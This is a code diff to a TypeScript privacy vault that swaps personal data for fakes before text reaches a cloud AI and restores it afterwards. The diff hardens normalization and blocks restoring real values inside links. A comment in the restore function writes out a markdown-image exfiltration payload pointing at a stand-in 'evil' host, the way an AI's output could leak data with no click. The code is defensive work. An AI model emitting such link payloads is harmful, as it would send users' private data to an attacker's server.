@@ -3,6 +3,8 @@
 // mapping: no AI ever rewrites the answer, so nothing can be invented.
 import type { EntityType, Span } from '../types';
 import { FIRST_NAMES, LAST_NAMES, lookupFirstName, lookupLastName, escapeRe, type Culture, type Gender } from './detect/names';
+import { normalizeString } from './detect/normalize';
+import { termPattern } from './detect/policy';
 
 export interface Entry {
   real: string;
@@ -26,17 +28,31 @@ const randDigits = (n: number) => Array.from({ length: n }, () => rnd(10)).join(
 const stripAccents = (s: string) => s.normalize('NFD').replace(/\p{M}/gu, '');
 
 export function keyOf(value: string, type: EntityType): string {
-  if (DIGITISH.includes(type) || type === 'NATIONAL_ID') return type + ':' + value.replace(/[^\p{L}\p{N}]/gu, '').toUpperCase();
-  return stripAccents(value.replace(/\s+/g, ' ').trim().toLowerCase());
+  const v = normalizeString(value);
+  if (DIGITISH.includes(type) || type === 'NATIONAL_ID') return type + ':' + v.replace(/[^\p{L}\p{N}]/gu, '').toUpperCase();
+  if (type === 'POLICY') return 'POLICY:' + stripAccents(v.toLowerCase()).replace(/[^\p{L}\p{N}]/gu, '');
+  return stripAccents(v.replace(/\s+/g, ' ').trim().toLowerCase());
 }
+
+// separators people (or attackers) put between digits: space . / - : soft hyphen, zero-width
+const DIGIT_SEP = '[\\s./:\\-\\u00AD\\u200B-\\u200F\\u2060\\uFEFF]{0,2}';
 
 /** Regex source that matches a value even if separators/spaces change. */
 export function flexiblePattern(value: string, type: EntityType): string {
   if (DIGITISH.includes(type)) {
     const chars = [...value.replace(/[^\p{L}\p{N}+]/gu, '')];
-    return chars.map(escapeRe).join('[\\s.\\-]?');
+    return chars.map(escapeRe).join(DIGIT_SEP);
   }
+  if (type === 'POLICY' && /[\p{L}\p{N}]/u.test(value)) return termPattern(value);
   return value.trim().split(/\s+/).map(escapeRe).join('\\s+');
+}
+
+/** Character ranges of links in a text: restoring real data inside them would hand it to that host. */
+export function linkRanges(text: string): [number, number][] {
+  const out: [number, number][] = [];
+  for (const m of text.matchAll(/\b(?:https?|ftp|wss?):\/\/[^\s<>"'`]+|\bwww\.[^\s<>"'`]+|\]\([^)\s]+\)|\b(?:src|href|action)\s*=\s*["']?[^\s"'>]+/gi))
+    out.push([m.index!, m.index! + m[0].length]);
+  return out;
 }
 
 export class Vault {
@@ -86,12 +102,17 @@ export class Vault {
   fakeFor(real: string, type: EntityType, context: string): Entry {
     const existing = this.lookup(real, type);
     if (existing) return existing;
-    const ctx = context.toLowerCase();
+    // compare normalized forms: "4111​1111…" (zero-width) and "4111 1111\n…" ARE "4111 1111 1111 1111"
+    const ctx = normalizeString(context).toLowerCase();
+    const ctxKey = ctx.replace(/[^\p{L}\p{N}]/gu, '');
+    const realKey = keyOf(real, type);
     let fake = '';
     for (let i = 0; i < 25; i++) {
       fake = this.generate(real, type);
       const f = fake.toLowerCase();
-      if (f !== real.toLowerCase() && !this.fakes.has(f) && !ctx.includes(f) && !this.collidesWithReal(f)) break;
+      const digitish = DIGITISH.includes(type) || type === 'NATIONAL_ID';
+      const inContext = digitish ? ctxKey.includes(f.replace(/[^\p{L}\p{N}]/gu, '')) : ctx.includes(f);
+      if (keyOf(fake, type) !== realKey && !this.fakes.has(f) && !inContext && !this.collidesWithReal(f)) break;
     }
     const entry = { real, fake, type };
     this.add(entry);
@@ -120,7 +141,10 @@ export class Vault {
     }
   }
 
-  private generate(real: string, type: EntityType): string {
+  private generate(rawReal: string, type: EntityType): string {
+    // build fakes from the normalized value: Arabic-Indic / full-width digits become ASCII,
+    // invisible characters go away (a fake must never carry the real digits through)
+    const real = DIGITISH.includes(type) || type === 'NATIONAL_ID' ? normalizeString(rawReal) : rawReal;
     switch (type) {
       case 'PERSON':
         return this.fakePerson(real);
@@ -146,9 +170,13 @@ export class Vault {
       }
       case 'NATIONAL_ID': {
         if (/^\d{3}-\d{2}-\d{4}$/.test(real)) return `9${randDigits(2)}-${randDigits(2)}-${randDigits(4)}`; // 9xx: never issued
-        return real.replace(/[A-Z]/g, () => String.fromCharCode(65 + rnd(26))).replace(/\d/g, () => String(rnd(10)));
+        return real
+          .replace(/[A-Z]/g, () => String.fromCharCode(65 + rnd(26)))
+          .replace(/[a-z]/g, () => String.fromCharCode(97 + rnd(26)))
+          .replace(/\d/g, () => String(rnd(10)));
       }
       case 'IP':
+        if (real.includes(':')) return `2001:db8::${(rnd(0xffff) + 1).toString(16)}:${(rnd(0xffff) + 1).toString(16)}`; // RFC 3849 documentation range
         return `${pick(['192.0.2', '198.51.100', '203.0.113'])}.${1 + rnd(254)}`; // TEST-NET, reserved
       case 'SECRET':
         return `REDACTED_SECRET_${++this.secretIdx}`;
@@ -160,10 +188,10 @@ export class Vault {
         return pick(ADDRESSES);
       case 'POLICY':
       default: {
-        if (/^(project|projet|operation|opération)\b/i.test(real)) return `${real.split(/\s+/)[0]} ${pick(ANIMALS)}`;
+        if (/^(project|projet|operation|opération)\b/i.test(real)) return `${real.split(/[\s\-_.·]+/)[0]} ${pick(ANIMALS)}`;
         if (/\.(internal|corp|local|lan)\b/i.test(real)) return `host-${rnd(900) + 100}.example.internal`;
         if (/^[A-Z]{2,}-\d+$/.test(real)) return real.replace(/\d/g, () => String(rnd(10)));
-        if (/^[\p{L}&'’ ]{2,40}$/u.test(real) && real.trim().split(/\s+/).length <= 4) return pick(FICTIONAL_ORGS); // client / company names
+        if (/^[\p{L}&'’ \-_.]{2,40}$/u.test(real) && real.trim().split(/[\s\-_.]+/).length <= 4) return pick(FICTIONAL_ORGS); // client / company names
         return `Term-${pick(ANIMALS)}`;
       }
     }
@@ -187,19 +215,37 @@ export class Vault {
 
   /** Replace every occurrence of every known real value (not only the detected spans). */
   seal(text: string, spans: Span[]): { sealed: string; used: Entry[] } {
-    for (const s of spans) this.fakeFor(s.value, s.type, text);
     const used = new Map<string, Entry>();
+    // 1) exact positions of what was detected (survives invisible chars inside a value)
+    const cuts: { start: number; end: number; entry: Entry; m: string }[] = [];
+    for (const s of spans) {
+      const entry = this.fakeFor(s.value, s.type, text);
+      cuts.push({ start: s.start, end: s.end, entry, m: text.slice(s.start, s.end) });
+    }
+    // 2) every other occurrence of every known real value (earlier messages included)
     const entries = [...this.entries.values()].sort((a, b) => b.real.length - a.real.length);
-    if (!entries.length) return { sealed: text, used: [] };
-    const re = new RegExp(entries.map((e) => `(?<![\\p{L}\\p{N}])(?:${flexiblePattern(e.real, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
-    const sealed = text.replace(re, (m) => {
-      const e = this.findByReal(m);
-      if (!e) return m;
-      // names are only names when capitalised ("Said" the person vs "said" the verb)
-      if (e.type === 'PERSON' && /^[a-z]/.test(m)) return m;
-      used.set(e.fake, e);
-      return matchCase(m, e.fake);
-    });
+    if (entries.length) {
+      const re = new RegExp(entries.map((e) => `(?<![\\p{L}\\p{N}])(?:${flexiblePattern(e.real, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
+      for (const mm of text.matchAll(re)) {
+        const start = mm.index!;
+        const end = start + mm[0].length;
+        if (!mm[0] || cuts.some((c) => start < c.end && c.start < end)) continue;
+        const e = this.findByReal(mm[0]);
+        // names are only names when capitalised ("Said" the person vs "said" the verb)
+        if (!e || (e.type === 'PERSON' && /^[a-z]/.test(mm[0]))) continue;
+        cuts.push({ start, end, entry: e, m: mm[0] });
+      }
+    }
+    cuts.sort((a, b) => a.start - b.start);
+    let sealed = '';
+    let pos = 0;
+    for (const c of cuts) {
+      if (c.start < pos) continue;
+      sealed += text.slice(pos, c.start) + matchCase(c.m, c.entry.fake);
+      used.set(c.entry.fake, c.entry);
+      pos = c.end;
+    }
+    sealed += text.slice(pos);
     return { sealed, used: [...used.values()] };
   }
 
@@ -225,7 +271,13 @@ export class Vault {
     for (const e of entries) byFake.set(keyOf(e.fake, e.type), e);
     const re = new RegExp(entries.map((e) => `(?<![\\p{L}\\p{N}])(?:${flexiblePattern(e.fake, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
     let restored = 0;
-    const text = answer.replace(re, (m) => {
+    // Never put real data inside a link the AI wrote: `![x](https://evil/?d=<fake>)` would
+    // otherwise become a zero-click exfiltration of the real value. The fake stays there.
+    const links = linkRanges(answer);
+    const inLink = (i: number) => links.some(([s, e]) => i >= s && i < e);
+    const text = answer.replace(re, (m, ...args) => {
+      const offset = args[args.length - 2] as number;
+      if (inLink(offset)) return m;
       let e: Entry | undefined;
       for (const t of new Set(entries.map((x) => x.type))) {
         e = byFake.get(keyOf(m, t));
@@ -237,16 +289,19 @@ export class Vault {
     });
     // near-misses: the cloud reformatted a fake so it could not be matched exactly
     const unrestored: string[] = [];
+    // fakes deliberately left inside links are reported by the link check, not here
+    let scan = text;
+    for (const [s, e] of linkRanges(text)) scan = scan.slice(0, s) + ' '.repeat(e - s) + scan.slice(e);
     for (const e of entries) {
       if (DIGITISH.includes(e.type)) {
         const tail = e.fake.replace(/\D/g, '').slice(-6);
-        if (tail.length === 6 && new RegExp(tail.split('').join('[\\s.\\-]?')).test(text)) unrestored.push(e.fake);
+        if (tail.length === 6 && new RegExp(tail.split('').join('[\\s.\\-]?')).test(scan)) unrestored.push(e.fake);
       } else if (e.type === 'EMAIL') {
         const local = e.fake.split('@')[0];
-        if (text.toLowerCase().includes(local)) unrestored.push(e.fake);
+        if (scan.toLowerCase().includes(local)) unrestored.push(e.fake);
       } else if (e.type === 'PERSON' || e.type === 'POLICY' || e.type === 'ORG') {
         const f = stripAccents(e.fake.toLowerCase());
-        if (f.length >= 4 && stripAccents(text.toLowerCase()).includes(f) && !text.includes(e.real)) unrestored.push(e.fake);
+        if (f.length >= 4 && stripAccents(scan.toLowerCase()).includes(f) && !scan.includes(e.real)) unrestored.push(e.fake);
       }
     }
     return { text, restored, unrestored: [...new Set(unrestored)] };
